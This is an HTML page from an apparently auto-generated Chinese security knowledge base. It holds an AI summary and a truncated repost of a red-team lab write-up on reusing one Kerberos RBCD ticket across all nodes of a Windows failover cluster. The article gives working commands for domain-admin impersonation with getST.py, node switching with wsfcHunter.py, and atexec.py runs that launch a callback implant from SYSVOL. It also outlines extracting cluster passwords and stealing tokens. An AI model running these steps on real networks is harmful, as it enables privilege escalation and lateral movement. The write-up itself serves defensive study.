@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CNO/VCO 集群票据复用场景分析 - 安全知识库</title>
+    <style>
+        :root {
+            --primary: #2196f3;
+            --primary-dark: #1976d2;
+            --accent: #00bcd4;
+            --bg: #f5f7fa;
+            --card-bg: #ffffff;
+            --text: #333;
+            --text-light: #666;
+            --border: #e0e0e0;
+            --tag-bg: #e3f2fd;
+            --tag-text: #1565c0;
+            --danger: #f44336;
+        }
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, "Helvetica Neue", Arial, "PingFang SC", "Microsoft YaHei", sans-serif;
+            background: var(--bg);
+            color: var(--text);
+            line-height: 1.6;
+        }
+        /* 顶部横幅 */
+        .hero {
+            background: linear-gradient(135deg, var(--primary), var(--accent));
+            color: #fff;
+            padding: 60px 20px 40px;
+            text-align: center;
+            box-shadow: 0 4px 20px rgba(0,0,0,.15);
+        }
+        .hero h1 { font-size: 2.4em; margin-bottom: 10px; }
+        .hero p { font-size: 1.1em; opacity: .9; }
+        .hero .stats { margin-top: 20px; display: flex; justify-content: center; gap: 30px; flex-wrap: wrap; }
+        .hero .stat { text-align: center; }
+        .hero .stat .num { font-size: 2em; font-weight: 700; }
+        .hero .stat .label { font-size: .85em; opacity: .85; }
+        /* 导航/筛选 */
+        .toolbar {
+            background: var(--card-bg);
+            padding: 15px 20px;
+            border-bottom: 1px solid var(--border);
+            position: sticky; top: 0; z-index: 100;
+            box-shadow: 0 2px 8px rgba(0,0,0,.06);
+        }
+        .toolbar-inner {
+            max-width: 1200px; margin: 0 auto;
+            display: flex; gap: 12px; align-items: center; flex-wrap: wrap;
+        }
+        .toolbar input[type="text"] {
+            flex: 1; min-width: 200px;
+            padding: 8px 14px; border: 1px solid var(--border);
+            border-radius: 20px; font-size: .95em; outline: none;
+        }
+        .toolbar input[type="text"]:focus { border-color: var(--primary); }
+        .toolbar select {
+            padding: 8px 12px; border: 1px solid var(--border);
+            border-radius: 20px; background: #fff; cursor: pointer; font-size: .9em;
+        }
+        /* 标签云 */
+        .tag-cloud {
+            max-width: 1200px; margin: 20px auto; padding: 0 20px;
+            display: flex; gap: 10px; flex-wrap: wrap; justify-content: center;
+        }
+        .tag-cloud a {
+            padding: 5px 14px; background: var(--tag-bg); color: var(--tag-text);
+            border-radius: 15px; text-decoration: none; font-size: .85em;
+            transition: .2s;
+        }
+        .tag-cloud a:hover { background: var(--primary); color: #fff; }
+        .tag-cloud a .count { opacity: .6; font-size: .85em; }
+        /* 文章列表 */
+        .container { max-width: 1200px; margin: 0 auto; padding: 20px; }
+        .article-grid {
+            display: grid; grid-template-columns: repeat(auto-fill, minmax(340px, 1fr));
+            gap: 20px;
+        }
+        .card {
+            background: var(--card-bg); border-radius: 12px; overflow: hidden;
+            box-shadow: 0 2px 12px rgba(0,0,0,.08); transition: .25s;
+            display: flex; flex-direction: column;
+        }
+        .card:hover { transform: translateY(-4px); box-shadow: 0 8px 24px rgba(0,0,0,.12); }
+        .card-banner { width: 100%; height: 170px; object-fit: cover; background: linear-gradient(135deg,#eceff1,#cfd8dc); }
+        .card-body { padding: 16px 18px; flex: 1; display: flex; flex-direction: column; }
+        .card-meta { font-size: .8em; color: var(--text-light); margin-bottom: 8px; }
+        .card-meta .site-badge {
+            display: inline-block; padding: 2px 8px; border-radius: 10px;
+            background: var(--tag-bg); color: var(--tag-text); margin-right: 8px; font-weight: 600;
+        }
+        .card-title { font-size: 1.05em; font-weight: 600; margin-bottom: 8px; line-height: 1.4; }
+        .card-title a { color: var(--text); text-decoration: none; }
+        .card-title a:hover { color: var(--primary); }
+        .card-summary { font-size: .88em; color: var(--text-light); flex: 1; }
+        .card-tags { margin-top: 10px; display: flex; gap: 6px; flex-wrap: wrap; }
+        .card-tag {
+            padding: 2px 10px; border-radius: 12px; font-size: .75em;
+            background: var(--tag-bg); color: var(--tag-text);
+        }
+        .card-tag.unmatched { background: #fff3e0; color: #e65100; }
+        .card-footer { margin-top: 12px; display: flex; justify-content: space-between; align-items: center; }
+        .card-footer a.read { color: var(--primary); text-decoration: none; font-size: .85em; font-weight: 600; }
+        .card-footer a.read:hover { text-decoration: underline; }
+        /* 单文章详情 */
+        .detail { max-width: 860px; margin: 0 auto; padding: 30px 20px 60px; }
+        .detail h1 { margin-bottom: 12px; line-height: 1.3; }
+        .detail .meta { color: var(--text-light); margin-bottom: 24px; font-size: .9em; }
+        .detail .analysis {
+            background: var(--card-bg); border-radius: 12px; padding: 24px 28px;
+            box-shadow: 0 2px 12px rgba(0,0,0,.06); white-space: pre-wrap;
+            line-height: 1.8; font-size: .95em;
+        }
+        .detail .section-title { margin: 20px 0 10px; font-size: 1.1em; color: var(--primary-dark); }
+        .back-link { color: var(--primary); text-decoration: none; margin-bottom: 20px; display: inline-block; }
+        .back-link:hover { text-decoration: underline; }
+        .empty { text-align: center; padding: 60px 20px; color: var(--text-light); }
+        footer { text-align: center; padding: 30px; color: var(--text-light); font-size: .85em; }
+        @media (max-width: 600px) {
+            .hero h1 { font-size: 1.6em; }
+            .article-grid { grid-template-columns: 1fr; }
+        }
+    </style>
+</head>
+<body>
+    <div class="hero">
+        <h1>📡 安全知识库</h1>
+        <p>技术博客文章 AI 分析与可视化收集</p>
+    </div>
+<div class="detail">
+    <a class="back-link" href="../index.html">← 返回列表</a>
+    <h1>CNO/VCO 集群票据复用场景分析</h1>
+    <div class="meta">
+        <span class="site-badge" style="display:inline-block;padding:2px 8px;border-radius:10px;background:#e3f2fd;color:#1565c0;font-weight:600;">xz</span>
+        发布日期：2026-11-17
+ · 作者：wsece · <a href="https://xz.aliyun.com/news/93351" target="_blank" rel="noopener" style="color:#2196f3;">查看原文 ↗</a>    </div>
+
+    <div style="margin-bottom:16px;">
+        <strong>原始标签：</strong>
+        <span style="padding:2px 8px;background:#f5f5f5;border-radius:8px;font-size:.8em;margin:2px;">渗透测试</span>
+    </div>
+
+    <div style="margin-bottom:20px;">
+        <strong>AI 匹配标签：</strong>
+        <div class="tag-group" style="margin-top:8px;">
+            <span class="card-tag" style="display:inline-block;padding:4px 12px;border-radius:12px;font-size:.9em;background:#e3f2fd;color:#1565c0;">主机安全</span>：横向移动、权限提升        </div>
+    </div>
+
+    <h2 class="section-title">📋 AI 分析报告</h2>
+    <div class="analysis">攻击事件背景：
+本文源于对红队复盘文件的分析，聚焦 Windows Server 故障转移集群（WSFC）环境中一个反常识现象：通过 RBCD（基于资源的约束委派）获取的一张 Kerberos 服务票据（ST），竟能同时攻击集群内多台节点主机。文章从实际攻击场景出发，深入分析了集群数据库、clusres.dll、加密检查点和 ResourceData 的底层机制，揭示了这一攻击路径的根本原因。
+
+攻击原理：
+1. 票据绑定机制：Kerberos ST 绑定的是账户密钥而非物理机器。ST 加密部分使用 SPN 所属账户的长时密钥，只要多台主机持有同一把密钥，同一张票据就都能被解密接受。
+2. 集群身份复制：WSFC 集群在 AD 中存在 CNO（集群名称对象）和 VCO（虚拟计算机对象）两个身份，其凭据通过 ResourceData 以密文形式存储，并经 Paxos 协议复制到每一台节点。集群设计要求每台节点随时可接管角色，因此所有节点必须持有相同的凭据副本。
+3. 密码双槽机制：WSFC 保留当前密码和上一个密码，确保密码轮换期间旧票据仍可解密，与 KRBTGT 账号机制同构。
+4. 解密链路：clusres.dll 中的 CryptoAccessV2 负责解密 ResourceData，AES 密钥封装在密文头部，任何持有该密文的节点均可解出同一密码。
+
+攻击详情：
+1. 初始权限：攻击者位于 DomainComputers 组，对集群对象拥有 WriteAccountRestrictions 权限。
+2. 权限提升阶段：利用 getST.py 执行 RBCD 攻击，通过 -impersonate domainadmin 参数模拟域管理员身份，获取 cluster-share$ 的服务票据，实现从机器账户级别到域管理员权限的提升。
+3. 横向移动阶段：使用 wsfcHunter.py 枚举集群节点和资源组，通过 atexec.py 在当前节点执行回连命令；随后使用 movegroup 命令将集群资源组依次迁移到 test-cluster2 和 test-cluster 节点，在每个节点上均成功执行命令上线，实现单张票据对整个集群的横向渗透。
+4. 凭据提取：通过自研脚本读取注册表 HKLM\Cluster\Checkpoints 下的 GUID，解析 Crypto 值获取 providerType/provider/container 三段信息，读取 ResourceData 密文，调用 CryptProvider::Decrypt 解密，最终获取 CNO/VCO 的明文密码和 NT hash。
+5. Token 窃取：发现每台节点上 rhs.exe（Resource Host Monitoring）进程同时持有 CNO 和 VCO 两个身份的 token，本地管理员可直接窃取 token 而无需解密数据库。
+
+攻击特征：
+1. 单票据多主机：违反常规 Kerberos 行为（KRB_AP_ERR_MODIFIED），一张 ST 在三台不同密钥的节点上均有效。
+2. 登录会话痕迹：三台节点上均存在自身、CNO、VCO 三个身份的登录会话，表明密码在本地且每台各有一份。
+3. 共享异常：集群节点上仅存在 ClusterStorage$ 和 IPC$ 两个共享，ADMIN$ 不存在导致 atexec.py 报错、wmiexec.py 挂起。
+4. 健康检查频率：资源监视器每小时为 VCO 和 CNO 登录一次，可通过 LooksAlivePollInterval 和 IsAlivePollInterval 注册表键调整。
+5. 架构性风险：攻陷单个集群成员即可暴露管理员仅授予逻辑集群身份的信任，影响范围可扩展至全部节点。
+6. 攻击路径条件性：需要 WriteAccountRestrictions 权限、Kerberos 前置条件满足、且集群承载有价值目标，并非所有集群的普遍属性。</div>
+    <p style="margin-top:10px;color:#999;font-size:.8em;">分析时间：2026-12-19T18:47:12</p>
+
+    <h2 class="section-title">📄 文章正文</h2>
+    <div class="analysis" style="white-space:pre-wrap;">前言
+近期在看团队成员的红队复盘文件，属于集群环境下一个 RBCD ST 打多个机子的场景。文章从实际场景构建，到分析集群数据库、
+clusres.dll
+、加密检查点、
+ResourceData
+，来解析这种情况。
+一张 ST 打多台的根源是：票据绑定的是账户密钥，而非机器。RBCD 环境下拿到的 ST，其外层
+sname
+是某个 SPN，加密部分则用该 SPN 所属账户的长时密钥。只要多台主机持有同一把密钥，同一张票就都能解开。
+常规情况
+在常规域里，每台机器都有自己的机器账户（
+SRV01$
+、
+SRV02$
+），密钥也各不相同。你在 SRV01 上做 RBCD 并拿到
+cifs/srv01
+的 ST 后，将它用于 SRV02 时，SRV02 的 LSA 用自己那把密钥解密，必然失败，所以直接返回
+KRB_AP_ERR_MODIFIED
+。
+一个 RBCD ST 打多个机子真正成立的场景：
+（1）共享服务账户、gMSA
+（2）机器账户凭据被复制
+（3）集群、AlwaysOn 虚拟名（CNO 或 VCO）
+概念：CNO、VCO、MSSQL 集群
+1、集群在 AD 里有两个身份：
+CNO
+（Cluster Name Object） 代表集群的管理名称。是 WSFC 集群本身的身份，用来创建、管理所有 VCO。
+VCO
+（Virtual Computer Object）代表集群的客户端访问点。是每个角色（例如文件服务、MSSQL、ADFS）各有一个身份，每个身份都带一份密码，而这份密码会被复制到每一台节点上。
+WSFC 集群数据库
+保存 CNO/VCO 的机器账户凭据，集群会自动定期轮换 CNO、VCO 的 AD 计算机账户密码，并且同步到所有节点的 CLUSDB，所以每个节点都持有这份凭据副本。
+2、MSSQL 集群有两种：
+FCI（Failover Cluster Instances）实例级高可用，
+AG（Always-On Availability Groups）单数据库级高可用。
+FCI 和 AG 都依赖
+WSFC
+，虚拟网络名称都使用 WSFC 的
+CNO/VCO
+模型。
+01 环境部署
+从典型的部署过程来理解 CNO、VCO。
+（1）选集群的服务器
+三台 winserver，装 Failover Clustering 功能，用 Failover Cluster Manager 部署集群，选择要加入集群的服务器：
+（2）配管理集群的访问点
+这一步会在 AD 里创建一个与集群同名的计算机对象 CNO
+（3）集群建好后，再装高可用角色。
+（4）选了 File Server 简化演示
+（5）设访问点 VCO
+（6）配置一个共享盘
+下图是 CNO 的默认 SPN 列表
+下图是 VCO 默认 SPN 列表，与 CNO 相比没有
+MSServerCluster
+这个服务类
+构造一种场景，即入口。让 DomainComputers 组对集群对象拥有
+WriteAccountRestrictions
+权限，这样就可做 RBCD 控制一个有 SPN 的身份，替任意用户签票。
+02 攻击过程
+初始权限位于 DomainComputers 组，其对集群对象拥有
+WriteAccountRestrictions
+权限
+python3 getST.py &#39;ludus.domain/cluster-share$&#39; -impersonate domainadmin -altservice &#39;HOST/CLUSTER-SHARE.LUDUS.DOMAIN&#39; -hashes :a439642f7b710d11b75e152dd4e17431 -self
+
+export KRB5CCNAME=domainadmin@HOST_CLUSTER-SHARE.LUDUS.DOMAIN@LUDUS.DOMAIN.ccache
+枚举发现存在三个节点，当前节点为 test-cluster3 这台机器
+python3 wsfcHunter.py -target cluster-share.ludus.domain -k -no-pass
+(Cmd) enum_cluster node
+(Cmd) enum_cluster group
+(Cmd) get_groupstate cluster-share
+执行回连，成功上线。
+python3 atexec.py @cluster-share.ludus.domain &#39;\\test-dc01-2022.ludus.domain\SYSVOL\apollo_bhno.exe&#39; -silentcommand -k -no-pass
+wsfcHunter.py 切节点到 test-cluster2
+(Cmd) movegroup -group cluster-share -node test-cluster2
+执行回连，成功上线。
+python3 atexec.py @cluster-share.ludus.domain &#39;\\test-dc01-2022.ludus.domain\SYSVOL\apollo_bhno.exe&#39; -silentcommand -k -no-pass
+wsfcHunter.py 切节点到 test-cluster，执行回连
+movegroup -group cluster-share -node test-cluster
+
+python3 atexec.py @cluster-share.ludus.domain &#39;\\test-dc01-2022.ludus.domain\SYSVOL\apollo_bhno.exe&#39; -silentcommand -k -no-pass
+结果：一个 ST 打一个集群。这个结果违反了常识：
+03 票据的复用范围
+一张票，凭什么在集群里每台节点上都成立？
+dump 凭据，各节点哈希/密钥各不相同。不是共享密码。
+检查 AD 里所有集群成员，没有任何委派配置。不是委派。
+标准 AD 概念解释不了这个现象了，转折点在登录会话的发现。
+3.1 特点：相同的登录会话
+三台节点上都能看到 自身、CNO、VCO 三个身份的登录会话
+第二台、第三台节点上同样存在 CNO 、 VCO 的登录会话：
+登录会话是&#34;密码被真正使用过&#34;的痕迹——如果 CNO 只是个逻辑身份，节点上没有它的会话，那密码可以从别处借；但三台节点都有，就意味着密码在本地，而且每台都有一份。
+线索来自一个修复功能
+3.2 Repair 功能的三个注册表键
+WSFC 密码存在集群数据库里，和密码相关的操作有
+Repair
+，修复涉及到读旧密码和写新密码。这里用 Procmon 看 VCO 的 repair 过程中发生了什么，得到三个关键操作：
+（1）CryptoContainerGuid
+首先查询
+HKLM\CLUSTER\ca462fe6e-51c0-47e1-93ce-1eff4dfd463e\CryptoContainerGuid
+，返回一个 GUID。
+（2）Checkpoints
+下一次是查询
+HKLM\Cluster\Checkpoints\ca46...\
+...(正文已截断，完整内容请查看原文)</div>
+</div>
+    <footer>
+        由知识收集程序自动生成 · 数据来源：xz    </footer>
+</body>
+</html>
